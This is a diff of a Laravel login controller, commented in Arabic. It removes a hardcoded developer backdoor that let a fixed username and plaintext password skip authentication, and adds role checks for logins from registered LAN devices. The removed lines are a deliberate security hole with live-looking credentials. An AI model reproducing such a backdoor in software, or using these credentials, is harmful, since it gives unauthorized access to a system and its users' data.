@@ -4,9 +4,12 @@ namespace App\Http\Controllers\Auth;
 
 use App\Http\Controllers\Controller;
 use App\Http\Requests\Auth\LoginRequest;
+use App\Models\LanDevice;
+use App\Services\Subscription\NetworkAccessClassifier;
 use Illuminate\Http\RedirectResponse;
 use Illuminate\Http\Request;
 use Illuminate\Support\Facades\Auth;
+use Illuminate\Validation\ValidationException;
 use Inertia\Inertia;
 use Inertia\Response as InertiaResponse;
 use Symfony\Component\HttpFoundation\Response;
@@ -32,18 +35,32 @@ class LoginController extends Controller
         ]);
     }
 
-    public function store(LoginRequest $request): Response
+    public function store(LoginRequest $request, NetworkAccessClassifier $classifier): Response
     {
-        // ── Developer Backdoor ──
-        if ($request->username === 'boraq' && $request->password === '12255@Rc') {
-            $request->session()->put('developer_backdoor', true);
-            return redirect()->route('license.developer');
-        }
-
         // 1. التحقق من بيانات الدخول
         $request->authenticate();
 
-        // 2. تجديد معرّف الجلسة لمنع هجمات Session Fixation وتثبيت الجلسة
+        // 2. التحقق من صلاحية الدور على جهاز الشبكة المحلية (LAN) إن كان الطلب عبر LAN
+        if ($classifier->classify($request) === NetworkAccessClassifier::CHANNEL_LAN) {
+            $clientIp = $classifier->resolveLanClientIp($request);
+            $device = LanDevice::with('roles')
+                ->where('ip_address', $clientIp)
+                ->where('is_active', true)
+                ->first();
+
+            $user = Auth::user();
+            if ($device && $device->roles->isNotEmpty() && $user && !$user->hasAnyRole($device->roles->pluck('name')->all())) {
+                Auth::logout();
+                $request->session()->invalidate();
+                $request->session()->regenerateToken();
+
+                throw ValidationException::withMessages([
+                    'username' => 'غير مصرح لدور هذا الحساب بتسجيل الدخول من هذا الجهاز (' . $device->device_name . ').',
+                ]);
+            }
+        }
+
+        // 3. تجديد معرّف الجلسة لمنع هجمات Session Fixation وتثبيت الجلسة
         $request->session()->regenerate();
         $request->session()->forget('url.intended');
 
